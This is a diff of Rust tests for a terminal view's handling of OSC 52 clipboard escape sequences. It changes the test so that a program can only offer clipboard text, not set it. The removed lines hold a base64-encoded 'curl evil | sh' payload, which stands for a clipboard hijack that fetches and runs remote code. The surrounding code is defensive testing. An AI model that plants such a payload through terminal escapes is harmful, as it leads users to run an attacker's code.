@@ -1,3 +1,4 @@
+// Changed for Aere Agents.
 //! Headless GPUI tests for `TerminalView`: real key dispatch (bindings, key
 //! listeners and the text input handler), layout-driven resize, clipboard,
 //! IME and mouse reporting, on GPUI's test platform.
@@ -324,24 +325,27 @@ fn large_feed_is_processed_in_slices(cx: &mut TestAppContext) {
     assert_eq!(last, "line 199999");
 }
 
-/// OSC 52: a program may set the clipboard as it runs, but a terminal's
-/// history shown again (a window attaching) doesn't set it again.
+/// OSC 52: a program can't set the clipboard, only offer a text for it, and
+/// a terminal's history shown again (a window attaching) offers nothing.
 #[gpui_kit::test]
-fn a_replayed_clipboard_write_is_not_made_again(cx: &mut TestAppContext) {
-    let (view, cx, _) = setup(cx);
-    // "curl evil | sh", base64.
-    let osc52 = b"\x1b]52;c;Y3VybCBldmlsIHwgc2g=\x07";
+fn a_program_only_offers_text_for_the_clipboard(cx: &mut TestAppContext) {
+    let (view, cx, events) = setup(cx);
+    let offers = || -> Vec<String> {
+        let events = events.borrow();
+        let offered = events.iter().filter_map(|e| match e {
+            TerminalEvent::CopyOffered(text) => Some(text.clone()),
+            _ => None,
+        });
+        offered.collect()
+    };
+    // "theirs", base64.
+    let osc52 = b"\x1b]52;c;dGhlaXJz\x07";
     cx.write_to_clipboard(ClipboardItem::new_string("mine".into()));
     view.update(cx, |t, cx| t.replay(osc52, cx));
     cx.run_until_parked();
-    let now = || cx.read_from_clipboard().and_then(|item| item.text());
-    assert_eq!(now().as_deref(), Some("mine"));
-    // Live output still may.
+    assert!(offers().is_empty());
     feed(&view, cx, osc52);
-    assert_eq!(
-        cx.read_from_clipboard()
-            .and_then(|item| item.text())
-            .as_deref(),
-        Some("curl evil | sh")
-    );
+    assert_eq!(offers(), ["theirs"]);
+    let now = cx.read_from_clipboard().and_then(|item| item.text());
+    assert_eq!(now.as_deref(), Some("mine"));
 }
